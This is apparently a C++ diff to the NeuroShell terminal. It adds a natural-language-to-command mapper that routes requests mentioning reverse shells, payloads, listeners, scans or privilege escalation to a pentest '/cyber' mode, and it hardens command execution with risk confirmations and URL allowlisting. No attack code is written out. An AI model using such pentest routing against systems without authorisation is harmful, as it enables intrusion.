+            "execute a ", "execute ", "start a ", "launch a "
+        };
+        bool stripped = true;
+        while (stripped) {
+            stripped = false;
+            for (const auto& pref : prefixes) {
+                if (lower.rfind(pref, 0) == 0) {
+                    lower = lower.substr(pref.size());
+                    size_t nf = lower.find_first_not_of(" \t");
+                    if (nf != std::string::npos) lower = lower.substr(nf);
+                    stripped = true;
+                    break;
+                }
+            }
         }
 
-        NeuroShell::IPC::TranslationResult trans = ipcClient.Translate(input, fs::current_path().string());
-        if (trans.success && !trans.command.empty() && trans.command != input) {
-            return trans.command;
+        // Status / Tools / Targets / Report / Scope meta-intents
+        if (lower == "check status" || lower == "system status" || lower == "model status" ||
+            lower == "show status" || lower == "verify model status" || lower == "daemon status") {
+            return "/status";
+        }
+        if (lower == "check tools" || lower == "verify tools" || lower == "show tools" ||
+            lower == "list tools" || lower == "cyber tools" || lower == "installed tools" ||
+            lower == "check toolchain" || lower == "show toolchain") {
+            return "/tools";
+        }
+        if (lower == "show targets" || lower == "list targets" || lower == "view targets" ||
+            lower == "target graph" || lower == "show target graph" || lower == "discovered hosts" ||
+            lower == "discovered targets") {
+            return "/target";
+        }
+        if (lower == "generate report" || lower == "create report" || lower == "export report" ||
+            lower == "generate engagement report" || lower == "save report" || lower == "pentest report") {
+            return "/report";
+        }
+        if (lower == "show scope" || lower == "check scope" || lower == "view scope" || lower == "list scope") {
+            return "scope show";
+        }
+        if (lower.find("payload") != std::string::npos || lower.find("reverse shell") != std::string::npos ||
+            lower.find("listener") != std::string::npos || lower.find("staging server") != std::string::npos) return "/cyber";
+
+        // Local & Public IP Discovery
+        if (lower == "what is my ip" || lower == "whats my ip" || lower == "my ip" ||
+            lower == "my ip address" || lower == "show my ip" || lower == "show my ip address" ||
+            lower == "find my ip" || lower == "get my ip" || lower == "local ip" || lower == "check my ip") {
+#if defined(_WIN32)
+            return "ipconfig";
+#else
+            return "ip addr";
+#endif
+        }
+        if (lower.find("public ip") != std::string::npos || lower.find("external ip") != std::string::npos ||
+            lower.find("wan ip") != std::string::npos) {
+            return "curl -s https://api.ipify.org";
+        }
+
+        // Local Network / LAN / Wi-Fi Device Discovery
+        if ((lower.find("network") != std::string::npos || lower.find("wifi") != std::string::npos ||
+             lower.find("wi-fi") != std::string::npos || lower.find("lan") != std::string::npos) &&
+            (lower.find("scan") != std::string::npos || lower.find("device") != std::string::npos ||
+             lower.find("host") != std::string::npos || lower.find("connected") != std::string::npos ||
+             lower.find("who is") != std::string::npos || lower.find("discover") != std::string::npos ||
+             lower.find("show") != std::string::npos || lower.find("list") != std::string::npos ||
+             lower.find("find") != std::string::npos)) {
+            return "arp -a";
+        }
+        if (lower == "arp scan" || lower == "show arp table" || lower == "list arp" || lower == "discover local hosts") {
+            return "arp -a";
+        }
+
+        std::string target = ExtractTargetToken(lower);
+        if (!target.empty()) {
+            if (lower.find("scan") != std::string::npos || lower.find("fuzz") != std::string::npos ||
+                lower.find("vuln") != std::string::npos || lower.find("service version") != std::string::npos ||
+                lower.find("privilege escalation") != std::string::npos) return "/cyber";
+            if (lower.find("header") != std::string::npos || lower.find("http info") != std::string::npos) return "curl -ILs " + target;
+
+            // 7. Ping / Reachability / Alive check
+            if (lower.rfind("ping ", 0) == 0 || lower.find("is " + target + " alive") != std::string::npos ||
+                lower.find("is " + target + " online") != std::string::npos ||
+                lower.find("is " + target + " up") != std::string::npos ||
+                lower.find("check if " + target) != std::string::npos ||
+                lower.find("test connection to") != std::string::npos ||
+                lower.find("check connectivity to") != std::string::npos) {
+#if defined(_WIN32)
+                return "ping -n 4 " + target;
+#else
+                return "ping -c 4 " + target;
+#endif
+            }
+
+            // 8. Traceroute
+            if (lower.find("traceroute") != std::string::npos || lower.find("trace route") != std::string::npos ||
+                lower.find("tracert") != std::string::npos || lower.find("network path to") != std::string::npos) {
+#if defined(_WIN32)
+                return "tracert " + target;
+#else
+                return "traceroute " + target;
+#endif
+            }
+
+            // 9. DNS lookup
+            if (lower.find("dns") != std::string::npos || lower.find("nslookup") != std::string::npos ||
+                lower.find("resolve ") != std::string::npos) {
+                return "nslookup " + target;
+            }
+
+            // 10. Remote Access (SSH / RDP)
+            if (lower.find("rdp") != std::string::npos || lower.find("remote desktop") != std::string::npos) {
+                return "mstsc /v:" + target;
+            }
+            if (lower.find("ssh") != std::string::npos) {
+                return "ssh " + target;
+            }
+
+            // 11. General Port / Host Scan ("scan 192.168.29.54", "check open ports on 192.168.29.54", "open ports on 192.168.29.54")
+            if (lower.find("scan") != std::string::npos || lower.find("port") != std::string::npos ||
+                lower.find("nmap") != std::string::npos || lower.find("probe") != std::string::npos ||
+                lower.find("recon") != std::string::npos || lower.find("audit") != std::string::npos ||
+                lower.find("enumerate") != std::string::npos) {
+                return "/cyber";
+            }
         }
 
         return "";
     }
 
-    void HandleSlashApiKey() {
-        std::vector<MenuItem> providers = {
-            {"NATIVE", "Native On-Device AI (EmbeddingGemma 2 - 100% Offline Default)", "native"},
-            {"GROQ", "Ultra-Fast Cloud Inference", "groq"},
-            {"OPENAI", "GPT-4o, GPT-4o-mini", "openai"},
-            {"ANTHROPIC", "Claude 3.5 Sonnet", "anthropic"},
-            {"GEMINI", "Google DeepMind 1.5 Flash / Pro", "gemini"},
-            {"OPENROUTER", "100+ Models Multi-Provider Gateway", "openrouter"},
-            {"OLLAMA", "Local Private SLM (Air-Gapped / Offline)", "ollama"}
-        };
-
-        int curIdx = 0;
-        for (int i = 0; i < (int)providers.size(); ++i) {
-            if (providers[i].id == activeProvider) {
-                curIdx = i;
-                break;
+    class ScopedSpinner {
+        std::atomic<bool> stop_{false};
+        bool tty_{false};
+        std::thread worker_;
+    public:
+        ScopedSpinner(const std::string& label, bool interactive) {
+#if defined(_WIN32)
+            tty_ = interactive && (_isatty(_fileno(stdout)) != 0);
+#else
+            tty_ = interactive && (isatty(STDOUT_FILENO) != 0);
+#endif
+            if (!tty_) {
+                std::cout << "  " << C_MAGENTA << "⌬ " << label << C_RESET << "\n" << std::flush;
+                return;
+            }
+            worker_ = std::thread([this, label]() {
+                static constexpr const char* frames[] = {"⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"};
+                size_t i = 0;
+                while (!stop_.load(std::memory_order_relaxed)) {
+                    std::cout << "\r\033[2K  " << C_MAGENTA << frames[i % 10] << " " << label << C_RESET << std::flush;
+                    ++i;
+                    std::this_thread::sleep_for(std::chrono::milliseconds(80));
+                }
+            });
+        }
+        void Stop() {
+            if (!stop_.exchange(true)) {
+                if (worker_.joinable()) worker_.join();
+                if (tty_) {
+                    std::cout << "\r\033[2K" << std::flush;
+                }
             }
         }
+        ~ScopedSpinner() { Stop(); }
+    };
 
-        std::cout << "\n";
-        int choice = SelectMenu("Select LLM Provider", providers, curIdx);
-        if (choice < 0) return;
-
-        MenuItem selected = providers[choice];
-        std::string defaultModel = "embeddinggemma-2-270m";
-        if (selected.id == "groq") defaultModel = "llama-3.3-70b-versatile";
-        if (selected.id == "openai") defaultModel = "gpt-4o-mini";
-        if (selected.id == "anthropic") defaultModel = "claude-3-5-sonnet-20241022";
-        if (selected.id == "gemini") defaultModel = "gemini-1.5-flash";
-        if (selected.id == "openrouter") defaultModel = "meta-llama/llama-3.3-70b-instruct";
-        if (selected.id == "ollama") defaultModel = "phi3:mini";
-
-        if (selected.id == "native") {
-            SaveConfig("native", "embeddinggemma-2-270m");
-            std::cout << "  " << C_GREEN << "✅ Provider set to Native On-Device AI (100% Offline & Private). Zero API keys required!" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Default Model: embeddinggemma-2-270m" << C_RESET << "\n\n";
-            return;
+    static std::string FormatProvenanceBadge(const std::string& source, double latencyMs) {
+        if (source.empty()) return "";
+        std::string label = "Rule";
+        if (source == "native_ai") label = "BGE-Small";
+        else if (source == "local_slm") label = "Coder-0.5B";
+        else if (source == "local_slm_multi") label = "Coder-0.5B Plan";
+        else if (source == "cached" || source == "personal_cache" || source == "feedback") label = "Cached";
+        std::ostringstream oss;
+        if (latencyMs >= 1000.0) {
+            oss << std::fixed << std::setprecision(1) << (latencyMs / 1000.0) << "s";
+        } else {
+            double clamped = latencyMs > 0.1 ? latencyMs : 0.1;
+            if (clamped < 10.0) oss << std::fixed << std::setprecision(1) << clamped << "ms";
+            else oss << static_cast<long long>(std::llround(clamped)) << "ms";
         }
+        return "[" + label + " · " + oss.str() + "]";
+    }
 
-        if (selected.id == "ollama") {
-            SaveConfig("ollama", defaultModel);
-            std::cout << "  " << C_GREEN << "✅ Provider set to Ollama (Air-Gapped / Offline SLM). No API key needed!" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Default Model: " << defaultModel << C_RESET << "\n\n";
-            return;
+    std::string TranslateNaturalLanguage(const std::string& input, std::string& translatedShell,
+                                         bool isInteractive = true, std::string* outBadge = nullptr,
+                                         std::vector<NeuroShell::IPC::TranslationStep>* outSteps = nullptr,
+                                         bool* outAlreadyConfirmed = nullptr) {
+        // All NL routes use the same assessed Python result. Never reinterpret a
+        // rejected request through an unchecked fallback or shell-built script.
+        ScopedSpinner spinner("Resolving: '" + input + "'...", isInteractive);
+        if (!ipcClient.EnsureConnected()) {
+            NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipcClient, 25);
         }
-
-        std::string key = PromptMasked("Enter " + selected.label + " API Key");
-        if (key.empty()) {
-            std::cout << "  " << C_YELLOW << "⚠️ No key entered. Provider not updated." << C_RESET << "\n\n";
-            return;
+        auto trans = ipcClient.Translate(input, tabs[activeTabIdx].cwd,
+                                        isCyberEdition ? "cyber" : "standard", PlatformProcessRunner::TranslationShell());
+        spinner.Stop();
+        if (!trans.success || trans.command.empty() ||
+            (trans.risk_level != "SAFE" && trans.risk_level != "CAUTION" && trans.risk_level != "DANGER")) {
+            if (!trans.explanation.empty())
+                std::cout << "  " << C_YELLOW << trans.explanation << C_RESET << "\n";
+            return "";
         }
+        if (trans.is_multi_step && trans.steps.size() >= 2) {
+            std::string badge = FormatProvenanceBadge(trans.source, trans.latency_ms);
+            while (true) {
+                std::cout << "\n  " << C_CYAN << C_BOLD << "Multi-Step Plan (" << trans.steps.size() << " steps)" << C_RESET;
+                if (!badge.empty()) std::cout << "  " << C_MUTED << badge << C_RESET;
+                std::cout << "\n";
+                for (size_t i = 0; i < trans.steps.size(); ++i) {
+                    const auto& st = trans.steps[i];
+                    std::cout << "  " << C_YELLOW << "[" << (i + 1) << "/" << trans.steps.size()
+                              << " " << st.risk_level << "] " << C_WHITE << st.command << C_RESET;
+                    if (!st.explanation.empty()) {
+                        std::cout << "  " << C_MUTED << "— " << st.explanation << C_RESET;
+                    }
+                    std::cout << "\n";
+                }
+                std::cout << "  [y] Run plan  [x] Explain steps  [n] Cancel : ";
+                KeyEvent choice = terminal.ReadKey();
+                std::cout << choice.ch << "\n";
+                if (choice.ch == 'y' || choice.ch == 'Y') {
+                    if (outSteps) *outSteps = trans.steps;
+                    translatedShell = trans.shell;
+                    if (outBadge) *outBadge = badge;
+                    return trans.command;
+                }
+                if (choice.ch == 'x' || choice.ch == 'X') {
+                    for (size_t i = 0; i < trans.steps.size(); ++i) {
+                        ScopedSpinner expSpin("Explaining step...", isInteractive);
+                        auto expRes = ipcClient.ExplainCommand(trans.steps[i].command, trans.shell);
+                        expSpin.Stop();
+                        if (expRes.success) {
+                            std::cout << "  " << C_CYAN << "ℹ [" << (i + 1) << "] "
+                                      << dlpMasker.filter_stream(expRes.explanation) << C_RESET << "\n";
+                        }
+                    }
+                    continue;
+                }
+                return "";
+            }
+        }
+        std::string currentCmd = trans.command;
+        std::string currentRisk = trans.risk_level;
+        bool currentDestructive = trans.is_destructive;
+        bool confirmedInline = false;
+        if (trans.needs_confirmation || currentDestructive || currentRisk == "DANGER" || trans.confidence < 0.9) {
+            while (true) {
+                std::cout << "  " << C_YELLOW << "[" << currentRisk << "] "
+                          << currentCmd << C_RESET << "\n"
+                          << "  [y] Run  [e] Edit  [x] Explain  [n] Cancel : ";
+                KeyEvent choice = terminal.ReadKey();
+                std::cout << choice.ch << "\n";
+                if (choice.ch == 'y' || choice.ch == 'Y') {
+                    confirmedInline = true;
+                    break;
+                }
+                if (choice.ch == 'x' || choice.ch == 'X') {
+                    ScopedSpinner expSpin("Explaining command...", isInteractive);
+                    auto expRes = ipcClient.ExplainCommand(currentCmd, trans.shell);
+                    expSpin.Stop();
+                    if (expRes.success) {
+                        std::cout << "  " << C_CYAN << "ℹ " << dlpMasker.filter_stream(expRes.explanation)
+                                  << C_RESET << "\n";
+                    } else {
+                        std::cout << "  " << C_MUTED << "No additional explanation available." << C_RESET << "\n";
+                    }
+                    continue;
+                }
+                if (choice.ch == 'e' || choice.ch == 'E') {
+                    std::string edited = ReadLine(std::string("  ") + C_CYAN + "Edit ❯ " + C_RESET, currentCmd);
+                    if (!edited.empty()) {
+                        auto assessed = ipcClient.AssessCommand(edited, tabs[activeTabIdx].cwd, trans.shell);
+                        if (assessed.success && (!assessed.allowed || assessed.risk_level == "BLOCKED")) {
+                            std::cout << "  " << C_RED << "Blocked by policy: " << assessed.reason << C_RESET << "\n";
+                        } else {
+                            currentCmd = edited;
+                            if (assessed.success) {
+                                currentRisk = assessed.risk_level;
+                                currentDestructive = assessed.is_destructive;
+                            }
+                        }
+                    }
+                    continue;
+                }
+                return "";
+            }
+        }
+        translatedShell = trans.shell;
+        if (outBadge) {
+            *outBadge = FormatProvenanceBadge(trans.source, trans.latency_ms);
+        }
+        if (outAlreadyConfirmed) {
+            *outAlreadyConfirmed = confirmedInline;
+        }
+        return currentCmd;
+    }
 
-        SaveConfig(selected.id, defaultModel, key);
-        std::cout << "  " << C_GREEN << "✅ Successfully configured " << selected.label << "!" << C_RESET << "\n";
-        std::cout << "  " << C_MUTED << "Encrypted & Saved to ~/.neuroshell/config.toml" << C_RESET << "\n";
-        std::cout << "  " << C_MUTED << "Default Model: " << defaultModel << C_RESET << "\n\n";
+    void HandleSlashApiKey() {
+        if (!LoadConfig()) return;
+        std::vector<MenuItem> choices;
+        int current = 0;
+        for (const auto& provider : settings.providers) {
+            if (provider.id == activeProvider) current = static_cast<int>(choices.size());
+            choices.push_back({provider.name, provider.description, provider.id});
+        }
+        int selection = SelectMenu("Select LLM Provider", choices, current);
+        if (selection < 0) return;
+        const auto selected = settings.providers[static_cast<size_t>(selection)];
+        std::string key;
+        if (selected.needsKey) {
+            bool cancelled = false;
+            key = PromptMasked("API key (leave blank to keep a saved key)", cancelled);
+            if (cancelled) return;
+        }
+        if (SaveConfig(selected.id, selected.id == activeProvider ? activeModel : selected.model, key))
+            std::cout << "Provider configured: " << activeProvider << " / " << activeModel << "\n";
     }
 
     void HandleSlashModel() {
-        std::vector<MenuItem> models = {
-            {"embeddinggemma-2-270m", "Native On-Device EmbeddingGemma 2 (Default)", "embeddinggemma-2-270m"},
-            {"llama-3.3-70b-versatile", "Groq Cloud • Ultra Fast", "llama-3.3-70b-versatile"},
-            {"gpt-4o-mini", "OpenAI • Efficient & Smart", "gpt-4o-mini"},
-            {"claude-3-5-sonnet-20241022", "Anthropic • Best Coding Agent", "claude-3-5-sonnet-20241022"},
-            {"gemini-1.5-flash", "Google • 1M Context Window", "gemini-1.5-flash"},
-            {"phi3:mini", "Ollama Local • Air-Gapped SLM", "phi3:mini"}
-        };
-
-        int curIdx = 0;
-        for (int i = 0; i < (int)models.size(); ++i) {
-            if (models[i].id == activeModel) {
-                curIdx = i;
-                break;
-            }
-        }
-
-        std::cout << "\n";
-        int choice = SelectMenu("Select Active AI Model", models, curIdx);
-        if (choice < 0) return;
-
-        MenuItem selected = models[choice];
-        SaveConfig(activeProvider, selected.id);
-        std::cout << "  " << C_GREEN << "✅ Active Model switched to: " << C_BOLD << C_WHITE << selected.id << C_RESET << "\n\n";
+        if (!LoadConfig()) return;
+        std::cout << "Provider: " << activeProvider << " | Current model: " << activeModel << "\n";
+        auto model = ReadLine("Model name (empty cancels): ");
+        if (!model.empty() && SaveConfig(activeProvider, model))
+            std::cout << "Model configured: " << activeModel << "\n";
     }
 
     void HandleSlashTheme() {
@@ -3245,10 +4035,10 @@ public:
         // 3. Is substring match in cached repos?
         if (!g_cached_repos.empty()) {
             std::string lowerClean = clean;
-            std::transform(lowerClean.begin(), lowerClean.end(), lowerClean.begin(), ::tolower);
+            std::transform(lowerClean.begin(), lowerClean.end(), lowerClean.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
             for (const auto& r : g_cached_repos) {
                 std::string lowerR = r.name;
-                std::transform(lowerR.begin(), lowerR.end(), lowerR.begin(), ::tolower);
+                std::transform(lowerR.begin(), lowerR.end(), lowerR.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
                 if (lowerR.find(lowerClean) != std::string::npos) {
                     return r.name;
                 }
@@ -3259,6 +4049,7 @@ public:
     }
 
     void HandleReposCommand(const std::string& userOrOrg = "") {
+        if (!AllowOpaqueOperation("GitHub repository discovery")) return;
         if (userOrOrg.empty()) {
             std::cout << "\n  " << C_BOLD << C_CYAN << "🐙 Fetching Your GitHub Repositories..." << C_RESET << "\n\n";
         } else {
@@ -3420,8 +4211,9 @@ public:
     }
 
     void HandleGitHubCommand(const std::string& input) {
+        if (!AllowOpaqueOperation("GitHub CLI and its configured transports")) return;
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t s = lower.find_first_not_of(" \t");
         if (s != std::string::npos) lower = lower.substr(s);
 
@@ -3508,49 +4300,43 @@ public:
             std::string url = "https://github.com";
             if (userRes.exit_code == 0 && !userRes.output.empty()) {
                 size_t nl = userRes.output.find_first_of("\r\n");
-                url = userRes.output.substr(0, nl != std::string::npos ? nl : userRes.output.size());
+                std::string candidate = userRes.output.substr(0, nl != std::string::npos ? nl : userRes.output.size());
+                // Strictly allowlist https://github.com/... with safe URL characters (no shell metachars/quotes)
+                bool validUrl = candidate.rfind("https://github.com", 0) == 0 && candidate.size() < 256;
+                for (unsigned char ch : candidate) {
+                    if (!(std::isalnum(ch) || ch == ':' || ch == '/' || ch == '.' || ch == '-' || ch == '_')) {
+                        validUrl = false;
+                        break;
+                    }
+                }
+                if (validUrl) url = candidate;
             }
             std::cout << "\n  " << C_BOLD << C_CYAN << "🐙 Opening GitHub Profile: " << url << C_RESET << "\n\n";
 #if defined(NEUROSHELL_PLATFORM_WINDOWS)
-            PlatformProcessRunner::Execute("start \"\" \"" + url + "\"");
+            ShellExecuteA(NULL, "open", url.c_str(), NULL, NULL, SW_SHOWNORMAL);
 #elif defined(__APPLE__)
-            PlatformProcessRunner::Execute("open \"" + url + "\"");
+            neuroshell::safe_exec::RunStatus({"open", url});
 #else
-            PlatformProcessRunner::Execute("xdg-open \"" + url + "\"");
+            neuroshell::safe_exec::RunStatus({"xdg-open", url});
 #endif
             return;
         }
 
-        PlatformProcessRunner::Execute("gh " + sub);
+        // Route arbitrary /gh subcommands through the full policy/blast-radius/scope/DLP pipeline.
+        ExecuteCommand("gh " + sub);
     }
 
-    static std::string GetPythonBinary() {
-        fs::path root = PlatformFS::GetNeuroShellRoot();
-#if defined(NEUROSHELL_PLATFORM_WINDOWS)
-        fs::path rootVenv = root / ".venv" / "Scripts" / "python.exe";
-        if (fs::exists(rootVenv)) {
-            return "\"" + rootVenv.string() + "\"";
+    void RunPythonSlash(const std::string& command) {
+        if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipcClient)) {
+            std::cerr << "Python command service is unavailable\n";
+            return;
         }
-        if (fs::exists(".venv\\Scripts\\python.exe")) {
-            return "\"" + fs::absolute(".venv\\Scripts\\python.exe").string() + "\"";
-        }
-        if (fs::exists("..\\.venv\\Scripts\\python.exe")) {
-            return "\"" + fs::absolute("..\\.venv\\Scripts\\python.exe").string() + "\"";
-        }
-        return "python";
-#else
-        fs::path rootVenv = root / ".venv" / "bin" / "python";
-        if (fs::exists(rootVenv)) {
-            return "\"" + rootVenv.string() + "\"";
-        }
-        if (fs::exists(".venv/bin/python")) {
-            return "\"" + fs::absolute(".venv/bin/python").string() + "\"";
-        }
-        if (fs::exists("../.venv/bin/python")) {
-            return "\"" + fs::absolute("../.venv/bin/python").string() + "\"";
-        }
-        return "python3";
-#endif
+        auto result = ipcClient.ExecuteSlash(command, NeuroShell::Python::Utf8(fs::current_path()));
+        std::cout << result.output;
+        if (!result.success) std::cerr << result.error << "\n";
+        else if (!result.handled) std::cerr << "Unrecognized Python command: " << command << "\n";
+        auto verb = command.substr(0, command.find(' '));
+        if (verb == "/mode" || verb == "/edition" || verb == "/scope") LoadSession();
     }
 
     void HandleDownloadCommand(const std::string& input) {
@@ -3579,76 +4365,15 @@ public:
             return;
         }
 
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "downloader.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+        RunPythonFeatureText("download", args);
     }
 
-    void HandleScrapeCommand(const std::string& input) {
-        std::string args = input;
-        size_t sp = args.find(' ');
-        if (sp != std::string::npos) {
-            args = args.substr(sp + 1);
-        } else {
-            args = "";
-        }
-        size_t firstChar = args.find_first_not_of(" \t");
-        if (firstChar != std::string::npos) args = args.substr(firstChar);
-        else args = "";
-
-        if (args.empty()) {
-            std::cout << "\n  " << C_BOLD << C_CYAN << "🌐 NeuroShell Multi-Site Web Scraper" << C_RESET << "\n\n";
-            std::cout << "  " << C_YELLOW << "Usage: /scrape <url1,url2...> [--mode text|tables|links] [--selector <css>] [--out <file>]" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Capabilities:" << C_RESET << "\n";
-            std::cout << "    • Clean boilerplate-free Markdown & text extraction\n";
-            std::cout << "    • Automated HTML table extraction to terminal table, CSV, or JSON\n";
-            std::cout << "    • Hyperlink and downloadable document harvesting (PDFs, docs, zips)\n";
-            std::cout << "    • Concurrent multi-URL crawling across multiple websites\n";
-            std::cout << "    • Headless Chromium rendering for JavaScript-heavy SPAs\n\n";
-            std::cout << "  " << C_MUTED << "Examples:" << C_RESET << "\n";
-            std::cout << "    • /scrape https://news.ycombinator.com\n";
-            std::cout << "    • /scrape https://en.wikipedia.org/wiki/Artificial_intelligence --mode tables\n";
-            std::cout << "    • /scrape https://example.com --mode links\n";
-            std::cout << "    • /scrape https://site1.com,https://site2.com\n\n";
-            return;
-        }
-
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "scraper.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+    void HandleScrapeCommand(const std::string&) {
+        std::cout << "Scraping, harvesting and RAG are retired from the developer terminal. No action was performed.\n";
     }
 
-    void HandleHarvestCommand(const std::string& input) {
-        std::string args = input;
-        size_t sp = args.find(' ');
-        if (sp != std::string::npos) {
-            args = args.substr(sp + 1);
-        } else {
-            args = "";
-        }
-        size_t firstChar = args.find_first_not_of(" \t");
-        if (firstChar != std::string::npos) args = args.substr(firstChar);
-        else args = "";
-
-        if (args.empty()) {
-            std::cout << "\n  " << C_BOLD << C_MAGENTA << "🌾 NeuroShell Universal Harvester Pipeline" << C_RESET << "\n\n";
-            std::cout << "  " << C_YELLOW << "Usage: /harvest <url1,url2...> [--type pdf|csv|zip|all] [--dest <dir>] [--csv <path>]" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Capabilities:" << C_RESET << "\n";
-            std::cout << "    • Scrapes pages & portals, discovering all downloadable documents\n";
-            std::cout << "    • Extracts and adaptively formats HTML tables to console tables or CSV\n";
-            std::cout << "    • Streams bulk downloads with HTTP resume and SHA-256 integrity\n\n";
-            std::cout << "  " << C_MUTED << "Examples:" << C_RESET << "\n";
-            std::cout << "    • /harvest https://arxiv.org/list/cs.AI/recent --type pdf\n";
-            std::cout << "    • /harvest https://en.wikipedia.org/wiki/List_of_countries --csv countries.csv\n\n";
-            return;
-        }
-
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "harvester.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+    void HandleHarvestCommand(const std::string&) {
+        std::cout << "Scraping, harvesting and RAG are retired from the developer terminal. No action was performed.\n";
     }
 
     void HandleInspectCommand(const std::string& input) {
@@ -3663,50 +4388,23 @@ public:
         if (firstChar != std::string::npos) args = args.substr(firstChar);
         else args = "";
 
-        std::string pyBin = GetPythonBinary();
-        fs::path script = PlatformFS::GetNeuroShellRoot() / "operations" / "pager.py";
-        std::string cmd = pyBin + " \"" + script.string() + "\" " + args;
-        PlatformProcessRunner::Execute(cmd);
+        RunPythonFeatureText("inspect", args);
     }
 
     void HandlePipedTransform(const std::string& directive, const std::string& upstreamOutput) {
-        fs::path tempFile = PlatformFS::GetHomeDir() / ".neuroshell" / "pipe_data.tmp";
-        fs::create_directories(tempFile.parent_path());
-        std::ofstream ofs(tempFile, std::ios::binary);
-        ofs << upstreamOutput;
-        ofs.close();
-
-        std::string pyBin = GetPythonBinary();
-        fs::path root = PlatformFS::GetNeuroShellRoot();
-        std::string rootStr = root.string();
-        for (char& c : rootStr) { if (c == '\\') c = '/'; }
-
-        std::string escapedPath = tempFile.string();
-        for (char& c : escapedPath) { if (c == '\\') c = '/'; }
-
-        if (directive == "@table") {
-            std::string script = "import sys; sys.path.insert(0, '" + rootStr + "'); from ui.table_formatter import AdaptiveTableFormatter; print(AdaptiveTableFormatter().format_tsv(open('" + escapedPath + "', encoding='utf-8', errors='ignore').read(), title='Piped Table Output'))";
-            PlatformProcessRunner::Execute(pyBin + " -c \"" + script + "\"");
-        } else if (directive == "@json") {
-            std::string script = "import json; data=open('" + escapedPath + "', encoding='utf-8', errors='ignore').read(); print(json.dumps(json.loads(data), indent=2) if data.strip().startswith(('{','[')) else data)";
-            PlatformProcessRunner::Execute(pyBin + " -c \"" + script + "\"");
-        } else if (directive == "@inspect") {
-            fs::path pagerScript = root / "operations" / "pager.py";
-            PlatformProcessRunner::Execute(pyBin + " \"" + pagerScript.string() + "\" \"" + escapedPath + "\"");
-        } else if (directive == "@arrange") {
-            std::string script = "import sys; sys.path.insert(0, '" + rootStr + "'); from ui.table_formatter import AutoArranger; print(AutoArranger().arrange(open('" + escapedPath + "', encoding='utf-8', errors='ignore').read(), title='Arranged Output'))";
-            PlatformProcessRunner::Execute(pyBin + " -c \"" + script + "\"");
+        try {
+            NeuroShell::Python::InputFile input(upstreamOutput);
+            RunPythonFeature(directive.substr(1), {input.Path()});
+        } catch (const std::exception& error) {
+            std::cerr << "Output transformation failed: " << error.what() << "\n";
         }
-
-        std::error_code ec;
-        fs::remove(tempFile, ec);
     }
 
     bool autoArrangeMode = false;
 
     void HandleArrangeCommand(const std::string& input) {
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t sp = lower.find(' ');
         std::string arg = (sp != std::string::npos) ? lower.substr(sp + 1) : "";
         arg.erase(0, arg.find_first_not_of(" \t\r\n"));
@@ -3740,14 +4438,11 @@ public:
             }
         }
 
-        std::string pyBin = GetPythonBinary();
-        fs::path renderScript = PlatformFS::GetNeuroShellRoot() / "ui" / "markdown_renderer.py";
 
         // 1. Is it a local file?
         if (fs::exists(target) && !fs::is_directory(target)) {
             std::cout << "\n  " << C_BOLD << C_CYAN << "📖 Reading Local Document: " << C_BOLD << C_WHITE << target << C_RESET << "\n\n";
-            std::string cmd = pyBin + " \"" + renderScript.string() + "\" \"" + target + "\"";
-            PlatformProcessRunner::Execute(cmd);
+            RunPythonFeature("read", {target});
             return;
         }
 
@@ -3758,18 +4453,13 @@ public:
             return;
         }
         auto viewRes = neuroshell::safe_exec::RunCapture({"gh", "repo", "view", target});
-        if (viewRes.spawned && !viewRes.output.empty()) {
-            fs::path tempFile = PlatformFS::GetHomeDir() / ".neuroshell" / "readme_view.tmp";
-            fs::create_directories(tempFile.parent_path());
-            std::ofstream ofs(tempFile, std::ios::binary);
-            ofs << viewRes.output;
-            ofs.close();
-
-            std::string cmd = pyBin + " \"" + renderScript.string() + "\" \"" + tempFile.string() + "\"";
-            PlatformProcessRunner::Execute(cmd);
-
-            std::error_code ec;
-            fs::remove(tempFile, ec);
+        if (viewRes.spawned && viewRes.exit_code == 0 && !viewRes.output.empty()) {
+            try {
+                NeuroShell::Python::InputFile input(viewRes.output);
+                RunPythonFeature("read", {input.Path()});
+            } catch (const std::exception& error) {
+                std::cerr << "Cannot display README: " << error.what() << "\n";
+            }
             return;
         }
 
@@ -3821,7 +4511,7 @@ public:
                     }
 
                     std::string ext = entry.path().extension().string();
-                    std::transform(ext.begin(), ext.end(), ext.begin(), ::tolower);
+                    std::transform(ext.begin(), ext.end(), ext.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
                     bool isEnvFile = fn == ".env" || fn.rfind(".env.", 0) == 0;
                     if (!isEnvFile && scanExts.find(ext) == scanExts.end()) continue;
 
@@ -3962,6 +4652,7 @@ public:
     }
 
     void HandleUniversalOpenCommand(const std::string& rawInput) {
+        if (!AllowOpaqueOperation("external applications and browsers")) return;
         std::string target = rawInput;
         size_t s = target.find_first_not_of(" \t\r\n\"'");
         if (s != std::string::npos) target = target.substr(s);
@@ -3984,24 +4675,29 @@ public:
         }
 
         // 2. Numeric repo index (e.g. "open 1")
-        if (!target.empty() && std::all_of(target.begin(), target.end(), ::isdigit)) {
